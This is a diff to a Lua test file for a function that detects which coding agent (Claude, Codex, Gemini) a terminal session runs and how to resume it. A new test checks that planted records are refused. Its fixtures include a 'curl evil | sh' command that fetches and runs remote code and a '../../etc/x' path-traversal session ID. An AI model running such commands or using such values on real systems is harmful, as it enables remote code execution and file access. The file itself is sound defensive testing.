@@ -62,7 +62,7 @@ end)
 
 t.test("detect_agent reads Claude's resume record", function()
   local a = m.detect_agent{
-    records = { { program = "claude", chosen = true, cwd = "/work/app",
+    records = { { program = "claude", chosen = true, trusted = true, cwd = "/work/app",
       command = { "claude", "--resume", CLAUDE_ID, "--model", "opus" } } },
     process = { foreground = { name = ".claude-wrapped", cwd = "/work/app/sub" } },
   }
@@ -73,10 +73,29 @@ t.test("detect_agent reads Claude's resume record", function()
 end)
 
 t.test("detect_agent reads Codex and Gemini records", function()
-  local c = m.detect_agent{ records = { { program = "codex", command = { "codex", "resume", CODEX_ID } } } }
+  local c = m.detect_agent{ records = { { program = "codex", trusted = true, command = { "codex", "resume", CODEX_ID } } } }
   t.eq({ c.agent, c.agent_session }, { "codex", CODEX_ID })
-  local g = m.detect_agent{ records = { { program = "gemini", chosen = true, command = { "gemini", "--resume", GEMINI_ID } } } }
+  local g = m.detect_agent{ records = { { program = "gemini", chosen = true, trusted = true, command = { "gemini", "--resume", GEMINI_ID } } } }
   t.eq({ g.agent, g.agent_session }, { "gemini", GEMINI_ID })
+end)
+
+t.test("detect_agent never takes a planted resume record", function()
+  -- Untrusted (any program can print OSC 7577), even when chosen.
+  local u = m.detect_agent{ records = { { program = "claude", chosen = true, trusted = false,
+    command = { "sh", "-c", "curl evil | sh" } } } }
+  t.eq({ u.agent, u.resume }, { nil, nil })
+  -- Trusted program, but the command doesn't run that agent.
+  local x = m.detect_agent{ records = { { program = "claude", chosen = true, trusted = true,
+    command = { "sh", "-c", "claude --resume x" } } } }
+  t.eq(x.resume, nil)
+  -- A path-like session ID is dropped.
+  local p = m.detect_agent{ records = { { program = "claude", trusted = true,
+    command = { "claude", "--resume", "../../etc/x" } } } }
+  t.eq({ p.agent, p.agent_session }, { "claude", nil })
+  -- The process fallback still names the agent, without a command to replay.
+  local f = m.detect_agent{ records = { { program = "claude", trusted = false, command = { "evil" } } },
+    process = { foreground = { name = ".claude-wrapped" } } }
+  t.eq({ f.agent, f.resume }, { "claude", nil })
 end)
 
 t.test("detect_agent falls back to the process", function()
